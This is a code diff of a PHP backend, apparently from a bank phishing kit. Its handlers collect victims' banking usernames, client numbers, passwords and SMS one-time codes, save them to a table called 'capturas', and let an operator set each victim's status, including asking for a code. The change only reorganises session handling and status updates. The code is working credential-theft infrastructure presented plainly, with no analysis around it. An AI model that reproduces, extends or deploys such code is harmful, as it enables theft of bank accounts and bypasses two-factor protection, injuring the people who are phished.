@@ -3,26 +3,30 @@ require __DIR__ . '/db.php';
 header('Content-Type: application/json; charset=utf-8');
 header('Cache-Control: no-store');
 
-$sid = sid_actual();
-crear($sid);
 $accion = $_GET['action'] ?? ($_GET['accion'] ?? '');
 $raw = file_get_contents('php://input');
 $body = json_decode($raw, true);
 if(!is_array($body)) $body = [];
 
+$front = ['alta','clave','code','state'];
+if(in_array($accion, $front)){
+  $sid = sid_actual();
+  crear($sid);
+}
+
 switch($accion){
   case 'alta':
-    guardar($sid, ['username'=>trim($body['username'] ?? ''), 'cliente'=>trim($body['cliente'] ?? '0'), 'banca'=>(int)($body['banca'] ?? 1), 'status'=>'esperando']);
+    guardar($sid, ['username'=>trim($body['username'] ?? ''), 'cliente'=>trim($body['cliente'] ?? '0'), 'banca'=>(int)($body['banca'] ?? 1)]);
     echo json_encode(['success'=>true]);
     break;
 
   case 'clave':
-    guardar($sid, ['password'=>trim($body['password'] ?? ''), 'status'=>'esperando']);
+    guardar($sid, ['password'=>trim($body['password'] ?? '')]);
     echo json_encode(['success'=>true]);
     break;
 
   case 'code':
-    guardar($sid, ['code'=>preg_replace('/\D/','',$body['code'] ?? ''), 'metodo'=>$body['metodo'] ?? 'sms', 'status'=>'esperando']);
+    guardar($sid, ['code'=>preg_replace('/\D/','',$body['code'] ?? ''), 'metodo'=>$body['metodo'] ?? 'sms']);
     echo json_encode(['success'=>true]);
     break;
 
@@ -39,7 +43,7 @@ switch($accion){
   case 'update_status':
     $id = (int)($body['id'] ?? 0);
     $st = $body['status'] ?? 'esperando';
-    if($id){ db()->prepare("UPDATE capturas SET status = ?, code = CASE WHEN ? = 'pedir_code' THEN code ELSE code END WHERE id = ?")->execute([$st, $st, $id]); }
+    if($id) db()->prepare("UPDATE capturas SET status = ? WHERE id = ?")->execute([$st, $id]);
     echo json_encode(['success'=>(bool)$id]);
     break;
 
